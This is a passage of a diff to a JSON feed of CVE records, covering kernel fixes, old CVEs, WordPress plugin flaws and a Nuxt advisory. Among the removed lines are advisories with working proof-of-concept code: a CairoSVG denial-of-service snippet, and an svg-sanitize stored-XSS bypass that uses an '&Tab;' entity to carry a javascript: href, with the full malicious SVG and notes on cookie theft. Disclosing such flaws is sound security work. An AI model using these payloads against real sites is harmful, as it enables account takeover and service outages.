-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-99055",
-      "summary": "In the Linux kernel, the following vulnerability has been resolved:\n\ntcp: reject net_iov in zerocopy receive mapping hints\n\nAfter copying a readable prefix, receive_fallback_to_copy() asks\ntcp_zerocopy_set_hint_for_skb() where page mapping can resume. If the\nnext skb is unreadable, find_next_mappable_frag() passes its net_iov\nfragment to can_map_frag().\n\nskb_frag_page() returns NULL for a net_iov, but can_map_frag()\ndereferences it in PageCompound(). A v7.2 KASAN run on a connected TCP\nsocket with 64 readable bytes followed by a 4096-byte NET_IOV_DMABUF\nfragment reported:\n\n  BUG: KASAN: null-ptr-deref in can_map_frag\n  tcp_zerocopy_receive -> can_map_frag\n  Kernel panic - not syncing: KASAN: panic_on_warn set\n\nThe diagnostic inserted the net_iov directly because the test host has\nno devmem-capable NIC. Hardware end-to-end reachability remains untested\nand requires CONFIG_NET_DEVMEM plus a supported DMA-buf-bound RX queue.\n\nReject all net_iov fragments before skb_frag_page(). This covers both\nDMABUF and IOURING net_iov types while leaving page-backed checks\nunchanged. With the guard, the same queue copied the readable prefix,\nreturned a 4096-byte skip hint, and completed without a fault.",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2026-10-23",
-      "modified": "2026-10-23",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-99055",
-        "https://git.kernel.org/stable/c/1c7463ac0e99cc91c4eecc1b69a740ef1a619932",
-        "https://git.kernel.org/stable/c/3aa6f536a95eb0617c313ae2eb76fdfa85331f85",
-        "https://git.kernel.org/stable/c/563d3564513496b9ce3b3ba7a5154427554d0f06",
-        "https://git.kernel.org/stable/c/8b1f0af1fd5fd113432233ed8a3862ee7c30a84f"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-99050",
-      "summary": "In the Linux kernel, the following vulnerability has been resolved:\n\ngpio: mpsse: fix race when arming the IRQ poll worker\n\ngpio_mpsse_irq_enable() arms the poll worker before publishing it:\nschedule_work() runs before the worker is added to priv->workers. If\ngpio_mpsse_disconnect() walks the list in that window it misses the\nworker, and once disconnect returns, the USB core frees mpsse_priv\nwhile the orphaned gpio_mpsse_poll() work keeps accessing it, causing\na use-after-free.\n\nFix this by publishing and arming the worker in one irq_spin\ncritical section. Teardown walks the same list under irq_spin, so a\nworker found on the list is guaranteed to be armed, and\ncancel_work_sync() handles it whether it is queued or running.\n\nA worker armed after the disconnect walk would still be missed, so\nalso set a new priv->dying flag under irq_spin before the teardown\nwalk, and check it in the same critical section, freeing it via\nkfree_rcu() instead when the device is going away, since kfree()\nwould be called with the IRQ core's raw spinlock held and may sleep\non PREEMPT_RT. schedule_work() is safe to call with irq_spin held,\nand the next probe gets a fresh mpsse_priv, so the flag never needs\nto be cleared.\n\nThis issue was found by an in-house static analysis tool.",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2026-10-23",
-      "modified": "2026-10-23",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-99050",
-        "https://git.kernel.org/stable/c/76390ac0bca7e5058b7482eb4d951c3bda5df812",
-        "https://git.kernel.org/stable/c/7efa1a1953cd6b20b23a3524d5b4b81789c6ef25",
-        "https://git.kernel.org/stable/c/c0071ee496e1228976c72b096f529503222708a0"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-90599",
-      "summary": "A flaw has been found in Rizwan17 inventory-management-system up to 5e74a46b4b70623d0e4a0c9c4aee3bd1777185d2. This affects an unknown function of the file includes/process.php. Executing a manipulation can lead to cross-site request forgery. It is possible to launch the attack remotely. The exploit has been published and may be used. This product takes the approach of rolling releases to provide continious delivery. Therefore, version details for affected and updated releases are not available. The project was informed of the problem early through an issue report but has not responded yet.",
-      "cvssScore": 4.2,
-      "severity": "Medium",
-      "published": "2026-09-14",
-      "modified": "2026-09-14",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-90599",
-        "https://github.com/Rizwan17/inventory-management-system/issues/17",
-        "https://github.com/Rizwan17/inventory-management-system",
-        "https://github.com/user-attachments/files/30648539/poc_idor_updateuser.py",
-        "https://vuldb.com/cve/CVE-2026-90599"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1345",
-      "summary": "Unknown vulnerability in Sun StorEdge Enterprise Storage Manager (ESM) 2.1 for Solaris 8 and Solaris 9 allows local users with the \"ESMUser\" role to gain root access.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2004-06-21",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://secunia.com/advisories/11935/",
-        "http://sunsolve.sun.com/search/document.do?assetkey=1-26-57581-1&searchclause=security",
-        "http://www.ciac.org/ciac/bulletins/o-166.shtml",
-        "http://www.kb.cert.org/vuls/id/976470",
-        "http://www.securityfocus.com/bid/10580"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-0579",
-      "summary": "IRIX crontab creates temporary files with predictable file names and with the umask of the user, which could allow local users to modify another user's crontab file as it is being edited.",
-      "cvssScore": 3.7,
-      "severity": "Low",
-      "published": "2000-06-21",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-06/0204.html",
-        "http://www.securityfocus.com/bid/1413",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-06/0204.html",
-        "http://www.securityfocus.com/bid/1413"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-2128",
-      "summary": "Cross-site scripting (XSS) vulnerability in BRS WebWeaver 1.07 allows remote attackers to execute arbitrary script as other users via the query string to ISAPISkeleton.dll.",
-      "cvssScore": 6.8,
-      "severity": "Medium",
-      "published": "2004-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107531020924977&w=2",
-        "http://secunia.com/advisories/10741",
-        "http://www.brswebweaver.com/modules.php?op=modload&name=News&file=article&sid=1",
-        "http://www.osvdb.org/3741",
-        "http://www.securityfocus.com/bid/9516"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-89413",
-      "summary": "The Filter Gallery plugin for WordPress is vulnerable to authorization bypass in all versions up to, and including, 1.1.4. This is due to the plugin not properly verifying that a user is authorized to perform an action. This makes it possible for authenticated attackers, with subscriber-level access and above, to delete any arbitrary Filter Gallery records — including all associated filters, image mappings, settings, and details options — by supplying attacker-controlled gallery IDs. The nonce bypass requires omitting the nonce POST field entirely rather than submitting an invalid value, as a present-but-invalid nonce is correctly rejected.",
-      "cvssScore": 7.1,
-      "severity": "High",
-      "published": "2026-09-18",
-      "modified": "2026-09-18",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-89413",
-        "https://plugins.trac.wordpress.org/browser/filter-gallery/tags/1.1.4/filter-gallery.php#L1099",
-        "https://plugins.trac.wordpress.org/browser/filter-gallery/tags/1.1.4/filter-gallery.php#L1112",
-        "https://plugins.trac.wordpress.org/browser/filter-gallery/tags/1.1.4/filter-gallery.php#L1131",
-        "https://plugins.trac.wordpress.org/changeset?reponame=&old=3695415%40filter-gallery&new=3695415%40filter-gallery"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-79713",
-      "summary": "The Breeze Cache WordPress plugin before 2.5.15 does not include a set of tracking-related query parameters in its page-cache key while still caching pages requested with them, allowing unauthenticated attackers to have a page rendered under their own request context stored under, and served from, the clean URL's cache entry to every subsequent visitor.",
-      "cvssScore": 5.3,
-      "severity": "Medium",
-      "published": "2026-09-18",
-      "modified": "2026-09-18",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-79713",
-        "https://wpscan.com/vulnerability/7d62297b-40e3-445f-b970-9a34dcabd7c7"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-112111",
-      "summary": "The Bootstrap Shortcodes plugin for WordPress before 3.4.6 is vulnerable to stored XSS via the id attribute of the [bs_tcontent] shortcode. The bs_tcontent() shortcode handler in inc/bs_tabs.php emits the id attribute value into an unquoted HTML attribute. esc_attr() is applied, but it does not encode space characters, so a space in the supplied value terminates the attribute and any following text is parsed as additional HTML attributes, including JavaScript event handlers. This allows authenticated attackers with Contributor-level access and above to inject arbitrary web script that executes in the browser of any user who views the page and interacts with the injected element.",
-      "cvssScore": null,
-      "severity": "Medium",
-      "published": "2026-10-19",
-      "modified": "2026-10-19",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-112111",
-        "https://github.com/TheWebShop/bootstrap-shortcodes/commit/c26659ccb6ddb871c7dee1b77cb81cad63e7a75b",
-        "https://github.com/TheWebShop/bootstrap-shortcodes/releases/tag/3.4.6",
-        "https://plugins.trac.wordpress.org/browser/bootstrap-shortcodes/tags/3.4.4/inc/bs_tabs.php#L84",
-        "https://wordpress.org/plugins/bootstrap-shortcodes"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-107378",
-      "summary": "## Summary\n\nRendering an untrusted SVG whose `<path d=\"...\">` contains many segments is O(n²) CPU. A single `<path>` under 1 MiB burns tens of seconds. Two independent O(n²) sites in `cairosvg/path.py`:\n\n1. **Tokenizer** — the path-data parser consumes the `d` string with a `while string:` loop that repeatedly slices/re-scans the *remaining* string (each step is O(len remaining)), giving O(n²) over the whole attribute.\n2. **draw_markers** — marker handling drains `node.vertices` with `while node.vertices: ... node.vertices.pop(0)`; `list.pop(0)` is O(n), so draining n vertices is O(n²).\n\nBoth are hit on a normal render path (`svg2png`/`svg2pdf`), attacker controls only the SVG document.\n\n## PoC (installed cairosvg 2.9.0)\n\n```python\nimport cairosvg\nd = \"M0 0 \" + \"L1 1 \" * 100000\nsvg = f'<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"10\" height=\"10\"><path d=\"{d}\"/></svg>'\ncairosvg.svg2png(bytestring=svg.encode())   # ~4.4 s for a 488 KB doc\n```\n\n| path segments | SVG size | time |\n|---|---|---|\n| 50,000 | 244 KB | 1.14 s |\n| 100,000 | 488 KB | 4.36 s |\n| 200,000 | ~960 KB | ~18 s |\n\nDoubling segments ≈ 4× time ⇒ quadratic. Sub-MiB input ⇒ ~18 s CPU; any service rendering user-supplied SVG (thumbnails, avatars, PDF export) is a DoS target.\n\n## Reachability\n\nPublic API `svg2png` / `svg2pdf` / `svg2ps` on an untrusted SVG string.\n\n## Suggested fix\n\nTokenize with a single forward scan / index (or `re.finditer`) instead of re-slicing the remainder; drain `vertices` with an index or `collections.deque.popleft` instead of `list.pop(0)`. Optionally cap path-segment count.",
-      "cvssScore": 8.7,
-      "severity": "High",
-      "published": "2026-10-08",
-      "modified": "2026-10-08",
+      "published": "2026-09-16",
+      "modified": "2026-09-16",
       "cwe": {
-        "cwe_id": "CWE-407",
-        "name": "Inefficient Algorithmic Complexity"
+        "cwe_id": "CWE-400",
+        "name": "Uncontrolled Resource Consumption"
       },
       "references": [
-        "https://github.com/Kozea/CairoSVG/security/advisories/GHSA-c3jg-qh8m-j3h2",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-107378",
-        "https://github.com/Kozea/CairoSVG/commit/9d63f049f9988d0ddda3eb94564ac3a50a286523",
-        "https://github.com/Kozea/CairoSVG/commit/a4d585eb374724b79676e9cceaa9e9a1a4358565",
-        "https://github.com/Kozea/CairoSVG/releases/tag/2.9.1"
+        "https://github.com/modelcontextprotocol/rust-sdk/security/advisories/GHSA-9pj6-vhgr-3mwh",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-63128",
+        "https://github.com/modelcontextprotocol/rust-sdk/pull/934",
+        "https://github.com/modelcontextprotocol/rust-sdk/commit/dfa7fd6f9309deab60bea230b041be9a3fcda846",
+        "https://github.com/modelcontextprotocol/rust-sdk/releases/tag/rmcp-v2.0.0"
       ],
       "vulnerableProducts": [
-        "cairosvg pip"
+        "rmcp rust"
       ],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-107380",
-      "summary": "## Summary\n\nA crafted SVG bypasses `enshrined/svg-sanitize`'s href validation and delivers a `javascript:` URL through the sanitizer unchanged. The bypass exploits a semantic mismatch between XML entity resolution (used during sanitization) and HTML5 Named Character Reference resolution (used by the browser when the SVG is rendered inline).\n\n**This is a logic bug in svg-sanitize. It does NOT depend on any PHP ext/dom bug — it works on any PHP version.**\n\n**Affected installations:**\n- **enshrined/svg-sanitize:** 45.2M Packagist downloads, 1.3M/month, 90+ dependents\n- **WordPress Safe SVG plugin:** 1M+ active installs (inline SVG rendering via themes)\n- **TYPO3, Drupal** and 90+ other Packagist dependents\n\n## Vulnerability Details\n\n### Mechanism\n\n1. Attacker defines a DTD entity whose name collides with an HTML5 Named Character Reference:\n   ```xml\n   <!ENTITY Tab \"#\">\n   ```\n   In XML, `&Tab;` expands to the literal string `\"#\"` (from the DTD definition).\n   In HTML5, `&Tab;` is a Named Character Reference that resolves to U+0009 (TAB character).\n\n2. The SVG uses this entity in an href:\n   ```xml\n   <a href=\"&Tab;javascript:alert(document.domain)\">\n   ```\n\n3. **During sanitization** (XML context): `&Tab;` → `\"#\"` → the sanitizer sees `href=\"#javascript:alert(document.domain)\"` → starts with `#` → `isHrefSafeValue()` returns **TRUE** → passes through.\n\n4. **Sanitizer output:** `saveXML()` outputs the entity reference `&Tab;` (not the expanded value), and strips the DOCTYPE declaration.\n\n5. **In the browser** (HTML5 context): Without the DOCTYPE, `&Tab;` is resolved as the HTML5 Named Character Reference → U+0009 (TAB). The URL parser strips leading whitespace → `javascript:alert(document.domain)` **executes**.\n\n### Root Cause (Sanitizer.php)\n\n```php\n// isHrefSafeValue() — evaluates EXPANDED value (after XML entity resolution)\nprotected function isHrefSafeValue($value) {\n    if ('#' === substr($value, 0, 1)) {\n        return true;  // Fragment identifier — \"safe\"\n    }\n    // ...\n}\n\n// But saveXML() preserves the entity REFERENCE, not the expanded value\n// And the DOCTYPE (which defines the entity) is stripped from output\n// → semantic mismatch between validation and output contexts\n```\n\n## Proof of Concept\n\n### Malicious SVG (xss.svg)\n\n```xml\n<!DOCTYPE svg [<!ENTITY Tab \"#\">]>\n<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 400 120\">\n  <a href=\"&Tab;javascript:alert(document.domain)\">\n    <rect width=\"400\" height=\"120\" fill=\"#c00\" rx=\"12\"/>\n    <text x=\"200\" y=\"65\" fill=\"white\" font-size=\"20\" text-anchor=\"middle\">CLICK ME</text>\n  </a>\n</svg>\n```\n\n### Sanitizer processing\n\n```php\n<?php\nrequire_once 'vendor/autoload.php';\n\n$svg = file_get_contents('xss.svg');\n$sanitizer = new \\enshrined\\svgSanitize\\Sanitizer();\n$clean = $sanitizer->sanitize($svg);\necho $clean;\n```\n\n**Output:**\n```xml\n<svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 400 120\">\n  <a href=\"&Tab;javascript:alert(document.domain)\">\n    <rect width=\"400\" height=\"120\" fill=\"#c00\" rx=\"12\"/>\n    <text x=\"200\" y=\"65\" fill=\"white\" font-size=\"20\" text-anchor=\"middle\">CLICK ME</text>\n  </a>\n</svg>\n```\n\nThe `javascript:` href passes through the sanitizer. The DOCTYPE is stripped, but the `&Tab;` entity reference is preserved.\n\n### Browser exploitation\n\nEmbed the sanitized SVG inline in HTML:\n```html\n<div class=\"svg-container\">\n  <!-- sanitized SVG output inserted here -->\n  <svg xmlns=\"http://www.w3.org/2000/svg\" viewBox=\"0 0 400 120\">\n    <a href=\"&Tab;javascript:alert(document.domain)\">\n      <rect width=\"400\" height=\"120\" fill=\"#c00\" rx=\"12\"/>\n      <text x=\"200\" y=\"65\" fill=\"white\" font-size=\"20\" text-anchor=\"middle\">CLICK ME</text>\n    </a>\n  </svg>\n</div>\n```\n\n**Clicking the red rectangle executes `alert(document.domain)`.**\n\n**Confirmed:** Chrome 148. PoC file: `XSS_CONFIRMED_POC.html`\n\n### Exploitable Named Character References\n\nAny HTML5 Named Character Reference that expands to a URL-parser-ignored character:\n- `&Tab;` → U+0009 (Horizontal Tab)\n- `&NewLine;` → U+000A (Line Feed)\n\nThese are stripped by the URL parser's scheme extraction, allowing `javascript:` to be the effective scheme.\n\n## Impact\n\n### Stored XSS\n\n- Attacker uploads SVG as Author (WordPress) or via any svg-sanitize-protected upload endpoint\n- SVG passes sanitization — sanitizer reports no issues\n- When SVG is rendered inline in HTML page, clicking the link executes JavaScript in the page's origin\n- **Account takeover:** `document.cookie`, `fetch('/wp-admin/...')`, session hijacking\n\n### Context requirement\n\nThe sanitized SVG must be embedded **inline in HTML** (not as `<img src=\"file.svg\">`). Common scenarios:\n- WordPress themes that `echo file_get_contents($svg_path)` for inline SVG rendering\n- WordPress block editor SVG preview\n- Any web application rendering svg-sanitize output directly in HTML\n\nStandalone `<img src=\"...svg\">` is NOT affected (browser uses XML parser, `&Tab;` without DOCTYPE = XML parse error).\n\n## CVSS\n\n**CVSS 3.1: 6.1 (Medium)** — stored XSS, requires user click\n\n`AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N`\n\nWith session stealing / admin takeover chain: effective severity **High**.\n\n## Suggested Fix\n\n### Option 1: Strip DOCTYPE before parsing (recommended)\n\n```php\n$dirty = preg_replace('/<!DOCTYPE[^>]*(?:\\[.*?\\])?\\s*>/si', '', $dirty);\n```\n\nEliminates entity definitions entirely. No DTD entities = no collision.\n\n### Option 2: Validate href after serialization\n\n```php\n$clean = $this->xmlDocument->saveXML(...);\n// Post-serialization check: re-validate all href values in the OUTPUT\n// (catches entity references that bypass the XML-expanded check)\n```\n\n### Option 3: Expand entities before validation\n\nValidate `getAttribute()` return value AND the serialized form:\n```php\n$href = $element->getAttribute($attrName);\n$serialized = $this->xmlDocument->saveXML($element);\n// Check both for javascript: scheme\n```\n\n## Environment\n\n- enshrined/svg-sanitize 0.22.x\n- Chrome 148 (confirmed XSS execution)\n- PHP 8.3.24 (any version — bug is in PHP sanitizer logic, not ext/dom)\n\n**Reported by ExPatch Security Research — [expatch.llc](https://expatch.llc/)\nDenis Rostilov**",
+      "id": "CVE-2001-1411",
+      "summary": "Format string vulnerability in gm4 (aka m4) on Mac OS X may allow local users to gain privileges if gm4 is called by setuid programs.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2003-11-17",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://lists.apple.com/mhonarc/security-announce/msg00038.html",
+        "http://marc.info/?l=bugtraq&m=100368233714229&w=2",
+        "http://www.iss.net/security_center/static/10174.php",
+        "http://www.kb.cert.org/vuls/id/147587",
+        "http://lists.apple.com/mhonarc/security-announce/msg00038.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1412",
+      "summary": "nidump on MacOS X before 10.3 allows local users to read the encrypted passwords from the password file by specifying passwd as a command line argument.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "2003-11-17",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://lists.apple.com/mhonarc/security-announce/msg00038.html",
+        "http://lists.insecure.org/lists/bugtraq/2002/Sep/0128.html",
+        "http://marc.info/?l=bugtraq&m=99953038722104&w=2",
+        "http://securitytracker.com/id?1001946",
+        "http://www.securemac.com/macosxnidump.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-1169",
+      "summary": "nobo 1.2 allows remote attackers to cause a denial of service (crash) via a series of large UDP packets.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "1999-02-04",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/archive/1/12284",
+        "http://www.securityfocus.com/archive/1/12284"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0033",
+      "summary": "KTH Kerberos IV allows local users to change the configuration of a Kerberos server running at an elevated privilege by specifying an alternate directory using with the KRBCONFDIR environmental variable, which allows the user to gain additional privileges.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2001-02-16",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-12/0093.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-12/0105.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5738",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-12/0093.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-12/0105.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0034",
+      "summary": "KTH Kerberos IV allows local users to specify an alternate proxy using the krb4_proxy variable, which allows the user to generate false proxy responses and possibly gain privileges.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2001-02-16",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-12/0093.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-12/0105.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5733",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-12/0093.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-12/0105.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0497",
+      "summary": "Anonymous FTP is enabled.",
+      "cvssScore": 0,
+      "severity": "Low",
+      "published": "1999-01-01",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0497",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0497"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0523",
+      "summary": "ICMP echo (ping) is allowed from arbitrary hosts.",
+      "cvssScore": 0,
+      "severity": "Low",
+      "published": "1999-01-01",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://www.cve.org/CVERecord?id=CVE-1999-0523",
+        "https://www.cve.org/CVERecord?id=CVE-1999-0523"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-90775",
+      "summary": "PostGIS address_standardizer through 3.7.0 fails to validate the Weight parameter from caller-supplied rules tables before using it as an array index. Attackers can craft malicious rule rows with out-of-range Weight values to trigger out-of-bounds reads in the load_value array, causing the PostgreSQL backend process to crash and terminate all cluster sessions.",
+      "cvssScore": 6.5,
+      "severity": "Medium",
+      "published": "2026-09-13",
+      "modified": null,
+      "cwe": "CWE-125",
+      "references": [
+        "https://github.com/postgis/address_standardizer",
+        "https://github.com/postgis/address_standardizer/blob/e987949e0fccff6a0e7a6d3f86814d5c7a01f481/NEWS.md",
+        "https://github.com/postgis/address_standardizer/blob/v3.7.0/src/analyze.c#L860",
+        "https://github.com/postgis/address_standardizer/blob/v3.7.0/src/gamma.c#L301-L311",
+        "https://github.com/postgis/address_standardizer/commit/a5cb4b1360a040973092f13b1af97a718e7e104a"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0831",
+      "summary": "Buffer overflow in Fastream FTP++ 2.0 allows remote attackers to cause a denial of service and possibly execute arbitrary commands via a long username.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2000-11-14",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/win2ksecadvice/2000-q3/0109.html",
+        "http://archives.neohapsis.com/archives/win2ksecadvice/2000-q3/0109.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0832",
+      "summary": "Htgrep CGI program allows remote attackers to read arbitrary files by specifying the full pathname in the hdr parameter.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-11-14",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0208.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5476",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-08/0208.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5476"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0433",
+      "summary": "XFree86 startx command is vulnerable to a symlink attack, allowing local users to create files in restricted directories, possibly allowing them to gain privileges or cause a denial of service.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "1999-03-21",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0433",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0433"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0447",
+      "summary": "Local users can gain privileges using the debug utility in the MPE/iX operating system.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "1999-04-01",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www1.itrc.hp.com/service/cki/docDisplay.do?docId=HPSBMP9904-006",
+        "http://www1.itrc.hp.com/service/cki/docDisplay.do?docId=HPSBMP9904-006"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0587",
+      "summary": "Cross-site scripting (XSS) vulnerability in Infopop Ultimate Bulletin Board (UBB) 6.x allows remote authenticated users to execute arbitrary web script and gain administrative access via the \"displayed name\" attribute of the \"ubber\" cookie.",
+      "cvssScore": 6.9,
+      "severity": "Medium",
+      "published": "2003-08-18",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=105839276105934&w=2",
+        "http://marc.info/?l=bugtraq&m=105839276105934&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0588",
+      "summary": "admin.php in Digi-news 1.1 allows remote attackers to bypass authentication via a cookie with the username set to the name of the administrator, which satisfies an improper condition in admin.php that does not require a correct password.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2003-08-18",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=105839007002993&w=2",
+        "http://marc.info/?l=bugtraq&m=105839007002993&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1839",
+      "summary": "MS Analysis module 2.0 for PHP-Nuke allows remote attackers to obtain sensitive information via a direct request to (1) browsers.php, (2) mstrack.php, or (3) title.php, which reveal the full path in a PHP error message.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2004-03-22",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=108006319730976&w=2",
+        "http://www.securityfocus.com/bid/9946",
+        "http://marc.info/?l=bugtraq&m=108006319730976&w=2",
+        "http://www.securityfocus.com/bid/9946"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-114132",
+      "summary": "## Impact\n\nWith the default `router.options.sensitive: false`, Nuxt's page router resolves routes case-insensitively, so `/Admin` renders the same page as `/admin`. On the server, however, route rules were resolved with Nitro's route-rule matcher, which matches keys case-sensitively. A request whose path differs from a rule key only in letter case therefore rendered the page with none of that rule applied.\n\nEarlier fixes ([GHSA-mm7m-92g8-7m47](https://github.com/nuxt/nuxt/security/advisories/GHSA-mm7m-92g8-7m47), [GHSA-hxvh-4h3w-prp9](https://github.com/nuxt/nuxt/security/advisories/GHSA-hxvh-4h3w-prp9)) case-folded the route rules that the Nuxt app itself reads, such as `appMiddleware`. This advisory covers the rules applied on the server:\n\n- `redirect`: a rule used to send visitors away from a page, such as `'/admin/**': { redirect: '/login' }`, was skipped, and the page and its server-fetched data were rendered instead.\n- `headers`: per-route response headers, including security headers such as `Content-Security-Policy` or `X-Frame-Options`, were not sent.\n- `proxy`: the request was not proxied.\n- `ssr: false` and `noScripts`: the page was server-rendered, or shipped scripts, despite the rule.\n- `getRouteRules(event)` (auto-imported, or from `nuxt/server`) and `matchRouteRules` from `nuxt/server` returned no rules for the case variant.\n\n```ts\nexport default defineNuxtConfig({\n  routeRules: {\n    '/admin/**': { redirect: '/login' },\n  },\n})\n```\n\nWith this configuration, `/admin/secret` redirects to `/login`, but `/Admin/secret` rendered `app/pages/admin/secret.vue`.\n\n## Mitigating factors\n\n- Applications that set `router.options.sensitive: true` in `nuxt.config` are not affected, because their pages are only served for the exact case of the route.\n- Access checks performed in server middleware, route middleware attached with `definePageMeta`, or in the page's data fetching are not affected. The issue only affects protections that rely on a server-side route rule matching the request path.\n\n## Affected versions\n\n`nuxt` `<4.6.2`, including all Nuxt 3 releases, and `@nuxt/nitro-server` `<4.6.2`.\n\n## Patches\n\nFixed in `nuxt@4.6.2`. Nuxt 3 reached end of life on 31 July 2026 and will not receive a fix.\n\nNuxt now resolves server-side route rules itself, decoding and case-folding both the rule keys and the request path unless `router.options.sensitive` is set, and applies the result to Nitro's `redirect`, `headers` and `proxy` handling, the renderer, and the `getRouteRules` / `matchRouteRules` helpers.\n\nWhen routing is case-insensitive, patched releases change some behaviour:\n\n- Route rules also apply to case variants of server API routes. For example, `/API/x` now matches a `/api/**` `proxy` or `headers` rule.\n- Rule keys that differ only in letter case now resolve to the same path on the server, and the later key takes precedence.\n\nThe following are not changed by this fix:\n\n- `cache` and 